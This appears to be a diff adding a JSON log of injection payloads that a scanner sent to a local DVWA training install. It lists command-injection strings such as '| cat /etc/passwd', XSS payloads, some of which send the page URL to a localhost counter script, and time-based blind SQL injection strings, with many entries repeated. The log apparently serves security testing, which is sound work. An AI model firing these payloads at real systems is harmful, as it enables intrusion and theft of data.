@@ -1,0 +1,212 @@
+[
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/exec/",
+        "injection_type": "Osi",
+        "injection": [
+            "| cat /etc/passwd",
+            "; whoami",
+            "|| ls -la"
+        ],
+        "timestamp": "2025-03-22T13:59:23.058347"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_r/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>fetch('http://localhost/server/counter.php?vul=XssRequestBased&url=' + window.location.href);</script>",
+            "<body onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv2&url=' + encodeURIComponent(location.href))\">\nHello\n</body>",
+            "<svg onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv3&url=' + encodeURIComponent(location.href))\">\n</svg>"
+        ],
+        "timestamp": "2025-03-22T13:59:57.401954"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_r/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>fetch('http://localhost/server/counter.php?vul=XssRequestBased&url=' + window.location.href);</script>",
+            "<body onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv2&url=' + encodeURIComponent(location.href))\">\nHello\n</body>",
+            "<svg onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv3&url=' + encodeURIComponent(location.href))\">\n</svg>"
+        ],
+        "timestamp": "2025-03-22T13:59:57.401954"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_r/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>fetch('http://localhost/server/counter.php?vul=XssRequestBased&url=' + window.location.href);</script>",
+            "<body onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv2&url=' + encodeURIComponent(location.href))\">\nHello\n</body>",
+            "<svg onload=\"fetch('http://localhost/server/counter.php?vul=XssRequestBased_Lv3&url=' + encodeURIComponent(location.href))\">\n</svg>"
+        ],
+        "timestamp": "2025-03-22T13:59:57.401954"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_s/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>alert(1)</script>",
+            "\"><script>alert(document.domain)</script>",
+            "<img src=x onerror=alert('XSS')>",
+            "\"><svg onload=alert('XSS-4')>",
+            "<iframe src=javascript:alert('XSS-5')></iframe>",
+            "<iframe src=\"javascript:alert('XSS')\"></iframe>",
+            "%3Cscript%3Ealert('XSSFromGet')%3C%2Fscript%3E"
+        ],
+        "timestamp": "2025-03-22T14:03:20.416514"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_s/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>alert(1)</script>",
+            "\"><script>alert(document.domain)</script>",
+            "<img src=x onerror=alert('XSS')>",
+            "\"><svg onload=alert('XSS-4')>",
+            "<iframe src=javascript:alert('XSS-5')></iframe>",
+            "<iframe src=\"javascript:alert('XSS')\"></iframe>",
+            "%3Cscript%3Ealert('XSSFromGet')%3C%2Fscript%3E"
+        ],
+        "timestamp": "2025-03-22T14:03:20.416514"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_s/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>alert(1)</script>",
+            "\"><script>alert(document.domain)</script>",
+            "<img src=x onerror=alert('XSS')>",
+            "\"><svg onload=alert('XSS-4')>",
+            "<iframe src=javascript:alert('XSS-5')></iframe>",
+            "<iframe src=\"javascript:alert('XSS')\"></iframe>",
+            "%3Cscript%3Ealert('XSSFromGet')%3C%2Fscript%3E"
+        ],
+        "timestamp": "2025-03-22T14:03:20.416514"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_s/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>alert(1)</script>",
+            "\"><script>alert(document.domain)</script>",
+            "<img src=x onerror=alert('XSS')>",
+            "\"><svg onload=alert('XSS-4')>",
+            "<iframe src=javascript:alert('XSS-5')></iframe>",
+            "<iframe src=\"javascript:alert('XSS')\"></iframe>",
+            "%3Cscript%3Ealert('XSSFromGet')%3C%2Fscript%3E"
+        ],
+        "timestamp": "2025-03-22T14:03:20.416514"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_s/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>alert(1)</script>",
+            "\"><script>alert(document.domain)</script>",
+            "<img src=x onerror=alert('XSS')>",
+            "\"><svg onload=alert('XSS-4')>",
+            "<iframe src=javascript:alert('XSS-5')></iframe>",
+            "<iframe src=\"javascript:alert('XSS')\"></iframe>",
+            "%3Cscript%3Ealert('XSSFromGet')%3C%2Fscript%3E"
+        ],
+        "timestamp": "2025-03-22T14:03:20.416514"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_s/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>alert(1)</script>",
+            "\"><script>alert(document.domain)</script>",
+            "<img src=x onerror=alert('XSS')>",
+            "\"><svg onload=alert('XSS-4')>",
+            "<iframe src=javascript:alert('XSS-5')></iframe>",
+            "<iframe src=\"javascript:alert('XSS')\"></iframe>",
+            "%3Cscript%3Ealert('XSSFromGet')%3C%2Fscript%3E"
+        ],
+        "timestamp": "2025-03-22T14:03:20.416514"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_s/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>alert(1)</script>",
+            "\"><script>alert(document.domain)</script>",
+            "<img src=x onerror=alert('XSS')>",
+            "\"><svg onload=alert('XSS-4')>",
+            "<iframe src=javascript:alert('XSS-5')></iframe>",
+            "<iframe src=\"javascript:alert('XSS')\"></iframe>",
+            "%3Cscript%3Ealert('XSSFromGet')%3C%2Fscript%3E"
+        ],
+        "timestamp": "2025-03-22T14:03:20.416514"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/exec/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>alert(1)</script>",
+            "\"><script>alert(document.domain)</script>",
+            "<img src=x onerror=alert('XSS')>",
+            "\"><svg onload=alert('XSS-4')>",
+            "<iframe src=javascript:alert('XSS-5')></iframe>",
+            "<iframe src=\"javascript:alert('XSS')\"></iframe>",
+            "%3Cscript%3Ealert('XSSFromGet')%3C%2Fscript%3E"
+        ],
+        "timestamp": "2025-03-22T14:03:20.416514"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_r/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>alert(1)</script>",
+            "\"><script>alert(document.domain)</script>",
+            "<img src=x onerror=alert('XSS')>",
+            "\"><svg onload=alert('XSS-4')>",
+            "<iframe src=javascript:alert('XSS-5')></iframe>",
+            "<iframe src=\"javascript:alert('XSS')\"></iframe>",
+            "%3Cscript%3Ealert('XSSFromGet')%3C%2Fscript%3E"
+        ],
+        "timestamp": "2025-03-22T14:03:20.416514"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/xss_r/",
+        "injection_type": "Xss",
+        "injection": [
+            "<script>alert(1)</script>",
+            "\"><script>alert(document.domain)</script>",
+            "<img src=x onerror=alert('XSS')>",
+            "\"><svg onload=alert('XSS-4')>",
+            "<iframe src=javascript:alert('XSS-5')></iframe>",
+            "<iframe src=\"javascript:alert('XSS')\"></iframe>",
+            "%3Cscript%3Ealert('XSSFromGet')%3C%2Fscript%3E"
+        ],
+        "timestamp": "2025-03-22T14:03:20.416514"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/brute/",
+        "injection_type": "Blind sqli",
+        "injection": [
+            "' or sleep(3) or '1' = '2",
+            "\"1' AND SLEEP(3)--",
+            "1'); WAITFOR DELAY '0:0:3'--"
+        ],
+        "timestamp": "2025-03-22T14:07:13.031210"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/sqli/",
+        "injection_type": "Blind sqli",
+        "injection": [
+            "' or sleep(3) or '1' = '2",
+            "\"1' AND SLEEP(3)--",
+            "1'); WAITFOR DELAY '0:0:3'--"
+        ],
+        "timestamp": "2025-03-22T14:07:13.031210"
+    },
+    {
+        "url": "http://localhost/DVWA-master/vulnerabilities/sqli_blind/",
+        "injection_type": "Blind sqli",
+        "injection": [
+            "' or sleep(3) or '1' = '2",
+            "\"1' AND SLEEP(3)--",
+            "1'); WAITFOR DELAY '0:0:3'--"
+        ],
+        "timestamp": "2025-03-22T14:07:13.031210"
+    }
+]
